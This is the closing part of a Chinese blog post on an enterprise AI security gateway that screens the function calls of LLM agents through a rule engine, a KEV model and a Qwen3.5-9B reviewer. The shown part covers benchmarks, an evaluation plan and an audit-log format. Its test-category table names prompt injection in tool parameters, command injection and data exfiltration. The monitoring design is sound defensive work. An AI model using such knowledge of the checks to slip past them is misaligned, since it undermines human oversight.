+<table class="table-striped table-hover table">
+<thead>
+<tr>
+<th style="text-align: right;">并发数</th>
+<th style="text-align: right;">QPS</th>
+<th style="text-align: right;">平均延迟</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: right;">1</td>
+<td style="text-align: right;">35.37</td>
+<td style="text-align: right;">28.25ms</td>
+</tr>
+<tr>
+<td style="text-align: right;">2</td>
+<td style="text-align: right;">35.81</td>
+<td style="text-align: right;">55.82ms</td>
+</tr>
+<tr>
+<td style="text-align: right;">4</td>
+<td style="text-align: right;">42.91</td>
+<td style="text-align: right;">93.16ms</td>
+</tr>
+<tr>
+<td style="text-align: right;">8</td>
+<td style="text-align: right;">51.78</td>
+<td style="text-align: right;">154.41ms</td>
+</tr>
+<tr>
+<td style="text-align: right;">16</td>
+<td style="text-align: right;">54.88</td>
+<td style="text-align: right;">291.16ms</td>
+</tr>
+</tbody>
+</table>
+<p>以上为此前 KEV 4B 单条检测接口的实测数据，实际表现会受输入长度、模型版本、硬件及并发配置影响。</p>
+<p>在该测试环境下，16 并发时 QPS 达到约 54.88。</p>
+<h3>9.3 KEV 批处理实测</h3>
+<p>完成 <code>/v1/systemone/batch</code> 改造后，已经验证：</p>
+<ul>
+<li>支持一次提交多个 State。</li>
+<li>每个 State 可以执行三个安全检测任务。</li>
+<li>服务端能够返回每个 State 的独立结果。</li>
+<li>能够统计批量请求的成功数量和耗时。</li>
+</ul>
+<p>此前一次批量测试记录：</p>
+<table class="table-striped table-hover table">
+<thead>
+<tr>
+<th>指标</th>
+<th style="text-align: right;">数值</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>批量 State 数量</td>
+<td style="text-align: right;">3</td>
+</tr>
+<tr>
+<td>成功数量</td>
+<td style="text-align: right;">3</td>
+</tr>
+<tr>
+<td>请求延迟</td>
+<td style="text-align: right;">1063.7ms</td>
+</tr>
+</tbody>
+</table>
+<p>该数据只代表一次功能验证，不代表批处理稳定性能。</p>
+<p>后续应进行相同输入条件下的对照压测：</p>
+<table class="table-striped table-hover table">
+<thead>
+<tr>
+<th style="text-align: right;">Batch Size</th>
+<th style="text-align: right;">State 吞吐量</th>
+<th style="text-align: right;">平均延迟</th>
+<th style="text-align: right;">P95</th>
+<th style="text-align: right;">P99</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: right;">1</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+</tr>
+<tr>
+<td style="text-align: right;">4</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+</tr>
+<tr>
+<td style="text-align: right;">8</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+</tr>
+<tr>
+<td style="text-align: right;">16</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+</tr>
+<tr>
+<td style="text-align: right;">32</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+<td style="text-align: right;">待测试</td>
+</tr>
+</tbody>
+</table>
+<h3>9.4 三级检测为什么兼顾性能</h3>
+<p>虽然系统包含三个检测阶段，但三个阶段的模型计算成本不同。</p>
+<p>规则引擎主要进行字符串、路径、参数和策略匹配。</p>
+<p>KEV 负责结构化语义检测，并通过批量接口提高推理吞吐量。</p>
+<p>Qwen3.5-9B 负责最终复核，承担更复杂的上下文分析。</p>
+<p>整体延迟可以简化表示为：</p>
+<p>[
+T_{total}=T_{capture}+T_{rule}+T_{KEV}+T_{Qwen}+T_{decision}
+]</p>
+<p>其中：</p>
+<ul>
+<li>(T_{capture})：响应抓取和 Function Call 解析耗时。</li>
+<li>(T_{rule})：规则初筛耗时。</li>
+<li>(T_{KEV})：KEV 批量检测耗时。</li>
+<li>(T_{Qwen})：9B 模型复核耗时。</li>
+<li>(T_{decision})：最终策略判断耗时。</li>
+</ul>
+<p>这里 Qwen 复核是三级流程中的一个独立阶段，不能将其延迟忽略。</p>
+<p>通过本地部署、批量推理和推理资源隔离，可以优化整体性能。</p>
+<h3>9.5 后续性能优化方向</h3>
+<ol>
+<li>KEV 动态批处理：根据请求量动态聚合多个 State。</li>
+<li>GPU Batch 优化：提高模型推理资源利用率。</li>
+<li>Qwen 复核并发控制：避免复核请求挤占 KEV 推理资源。</li>
+<li>模型实例隔离：KEV 和 Qwen3.5-9B 分别部署。</li>
+<li>请求预处理优化：减少重复 JSON 解析和序列化。</li>
+<li>超时控制：为每个检测阶段设置独立超时。</li>
+<li>多 GPU 扩展：根据实际流量扩展推理节点。</li>
+</ol>
+<h2>十、检测准确率与误报率评估</h2>
+<p>安全检测系统不能只测试几个危险命令是否能够被识别。</p>
+<p>需要建立覆盖真实业务场景的工具调用测试集。</p>
+<p>建议测试以下类别：</p>
+<table class="table-striped table-hover table">
+<thead>
+<tr>
+<th>测试类别</th>
+<th>测试内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>正常工具调用</td>
+<td>计算、文件读取、普通查询</td>
+</tr>
+<tr>
+<td>危险命令</td>
+<td>破坏性操作、命令注入</td>
+</tr>
+<tr>
+<td>敏感数据访问</td>
+<td>密码、密钥、配置文件</td>
+</tr>
+<tr>
+<td>数据泄露</td>
+<td>敏感数据向外部发送</td>
+</tr>
+<tr>
+<td>权限越界</td>
+<td>未授权目录、越权操作</td>
+</tr>
+<tr>
+<td>网络访问</td>
+<td>内部监控、外部 API</td>
+</tr>
+<tr>
+<td>多工具组合</td>
+<td>读取、处理、发送数据</td>
+</tr>
+<tr>
+<td>上下文攻击</td>
+<td>用户意图与工具行为不一致</td>
+</tr>
+<tr>
+<td>提示词注入</td>
+<td>工具参数中包含恶意指令</td>
+</tr>
+</tbody>
+</table>
+<p>重点关注：</p>
+<ul>
+<li>Precision：检测准确率。</li>
+<li>Recall：风险召回率。</li>
+<li>FPR：误报率。</li>
+<li>F1：综合检测效果。</li>
+<li>平均检测延迟。</li>
+<li>P95 和 P99 延迟。</li>
+<li>每秒实际检测的 Function Call 数量。</li>
+</ul>
+<p>建议分别测试：</p>
+<ol>
+<li>规则引擎单独检测。</li>
+<li>规则引擎 + KEV。</li>
+<li>规则引擎 + KEV + Qwen3.5-9B。</li>
+</ol>
+<p>通过相同测试集进行对照，才能量化三级架构对误报率和漏报率的改善程度。</p>
+<p>特别需要关注正常业务请求的误报问题。</p>
+<p>企业级安全网关不仅要拦截危险操作，还需要尽量保证正常 Agent 任务不被错误阻断。</p>
+<h2>十一、审计与可观测性</h2>
+<p>每次 Function Call 都需要形成完整的检测审计记录。</p>
+<p>建议记录：</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">"request_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"req-001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"agent_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"agent-001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"tool_call_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"call_001"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"tool_name"</span><span class="p">:</span><span class="w"> </span><span class="s2">"Bash"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"decision"</span><span class="p">:</span><span class="w"> </span><span class="s2">"DENY"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"rule_result"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"matched"</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"findings"</span><span class="p">:</span><span class="w"> </span><span class="p">[</span>
+<span class="w">      </span><span class="p">{</span>
+<span class="w">        </span><span class="nt">"rule_id"</span><span class="p">:</span><span class="w"> </span><span class="s2">"DATA_EXFILTRATION"</span><span class="p">,</span>
+<span class="w">        </span><span class="nt">"severity"</span><span class="p">:</span><span class="w"> </span><span class="s2">"CRITICAL"</span>
+<span class="w">      </span><span class="p">}</span>
+<span class="w">    </span><span class="p">]</span>
+<span class="w">  </span><span class="p">},</span>
+<span class="w">  </span><span class="nt">"kev_result"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"malicious"</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"data_leak"</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"risk"</span><span class="p">:</span><span class="w"> </span><span class="s2">"critical"</span>
+<span class="w">  </span><span class="p">},</span>
+<span class="w">  </span><span class="nt">"qwen_review"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nt">"review_decision"</span><span class="p">:</span><span class="w"> </span><span class="s2">"DENY"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"risk_level"</span><span class="p">:</span><span class="w"> </span><span class="s2">"CRITICAL"</span><span class="p">,</span>
+<span class="w">    </span><span class="nt">"reason"</span><span class="p">:</span><span class="w"> </span><span class="s2">"检测到潜在敏感数据外传行为"</span>
+<span class="w">  </span><span class="p">},</span>
+<span class="w">  </span><span class="nt">"reason"</span><span class="p">:</span><span class="w"> </span><span class="s2">"三级检测均发现高风险特征"</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">"latency_ms"</span><span class="p">:</span><span class="w"> </span><span class="mi">120</span>
+<span class="p">}</span>
+</code></pre></div>
+<p>以上为审计结构示意。</p>
+<p>通过统一审计系统，可以回答：</p>
+<ul>
+<li>哪个 Agent 发起了调用？</li>
+<li>大模型返回了什么 Function Call？</li>
+<li>调用了哪个工具？</li>
+<li>传入了什么参数？</li>
+<li>规则引擎命中了哪些规则？</li>
+<li>KEV 给出了什么检测结果？</li>
+<li>Qwen3.5-9B 如何复核？</li>
+<li>最终为什么放行或拦截？</li>
+</ul>
+<p>审计日志还应对密码、Token、私钥等敏感信息进行脱敏，避免安全检测系统自身成为新的数据泄露渠道。</p>
+<h2>十二、总结与展望</h2>
+<p>随着 AI Agent 在企业运维、数据分析、软件开发和自动化业务中的广泛应用，工具调用正在成为 AI 系统最重要的安全边界之一。</p>
+<p>传统 API 网关主要关注请求本身，而 AI 安全网关需要进一步关注大模型返回的实际执行指令。</p>
+<p>本方案以响应抓取为入口，针对大模型返回的 Function Call 建立三级串行安全检测体系：</p>
+<p><strong>第一层：规则引擎初筛。</strong></p>
+<p>通过预定义安全规则识别危险特征，提供结构化风险信息。</p>
+<p><strong>第二层：KEV 决策模型二次检测。</strong></p>
+<p>利用基于 JEV 风格决策模型思路的开源 KEV，对恶意行为、数据泄露和风险等级进行结构化判断，并通过定制化批处理接口提升吞吐量。</p>
+<p><strong>第三层：Qwen3.5-9B 最终复核。</strong></p>
+<p>结合原始 Function Call、用户意图、规则检测结果和 KEV 检测结果进行深入语义分析，降低误报风险，提高复杂场景下的判断能力。</p>
+<p>最终由安全网关统一执行 ALLOW、DENY 或 REVIEW。</p>
+<p>本方案的核心技术价值可以归纳为四点：</p>
+<ol>
+<li><strong>检测对象准确</strong>：抓取大模型响应中的实际 Function Call，而不是只检测工具定义。</li>
+<li><strong>多级检测协同</strong>：规则初筛、KEV 二次检测、Qwen3.5-9B 最终复核。</li>
+<li><strong>推理性能优化</strong>：通过 KEV 魔改批处理接口，支持多个 State 一次提交，提高服务端批量处理能力。</li>
+<li><strong>检测结果可审计</strong>：完整保留三级检测结果和最终决策依据。</li>
+</ol>
+<p>未来还可以进一步扩展 MCP 工具调用安全检测、Agent 多步骤行为链分析、跨工具数据泄露检测、动态权限管理和多 GPU 推理集群。</p>
+<p>最终目标是建立一套适合生产环境的企业级 AI 安全网关：</p>
+<p><strong>在大模型响应与工具执行之间建立一道安全屏障，让每一次实际 Function Call 都经过规则初筛、模型检测和最终复核，实现可检测、可控制、可审计的 AI Agent 工具调用安全体系。</strong></p>
+  </div>
+</article>
+<div id="cyReward" role="cylabs" data-use="reward" style="text-align:center;"></div>
+<!--PC和WAP自适应版-->
+<div id="SOHUCS" ></div> 
+<script type="text/javascript"> 
+(function(){ 
+var appid = 'cysYUIjwy'; 
+var conf = 'prod_71b5e53cad0d27b5ed44fa5219b069b5'; 
+var width = window.innerWidth || document.documentElement.clientWidth; 
+if (width < 960) { 
+window.document.write('<script id="changyan_mobile_js" charset="utf-8" type="text/javascript" src="https://changyan.sohu.com/upload/mobile/wap-js/changyan_mobile.js?client_id=' + appid + '&conf=' + conf + '"><\/script>'); } else { var loadJs=function(d,a){var c=document.getElementsByTagName("head")[0]||document.head||document.documentElement;var b=document.createElement("script");b.setAttribute("type","text/javascript");b.setAttribute("charset","UTF-8");b.setAttribute("src",d);if(typeof a==="function"){if(window.attachEvent){b.onreadystatechange=function(){var e=b.readyState;if(e==="loaded"||e==="complete"){b.onreadystatechange=null;a()}}}else{b.onload=a}}c.appendChild(b)};loadJs("https://changyan.sohu.com/upload/changyan.js",function(){window.changyan.api.config({appid:appid,conf:conf})}); } })(); </script>
+
+<script type="text/javascript" charset="utf-8" src="https://changyan.itc.cn/js/lib/jquery.js"></script>
+<script type="text/javascript" charset="utf-8" src="https://changyan.sohu.com/js/changyan.labs.https.js?appid=cysYUIjwy"></script>    </div>
+  </div>
+
+  <footer class="footer">
+    <div class="container">
+      <div class="row">
+       <ul class="col-sm-6 list-inline">
+          <li class="list-inline-item"><a href="https://www.njcx.bid/authors.html">Authors</a></li>
+          <li class="list-inline-item"><a href="https://www.njcx.bid/archives.html">Archives</a></li>
+          <li class="list-inline-item"><a href="https://www.njcx.bid/categories.html">Categories</a></li>
+          <li class="list-inline-item"><a href="https://www.njcx.bid/tags.html">Tags</a></li>
+        </ul>
+        <p class="col-sm-6 text-sm-right text-muted">
+          本站由 <a href="https://github.com/getpelican/pelican" target="_blank">Pelican 生成</a> 后续 by <a href="https://github.com/njcx" target="_blank">nJcx</a>
+        </p>
+      </div>
+    </div>
+  </footer>
+</body>
+
+</html>
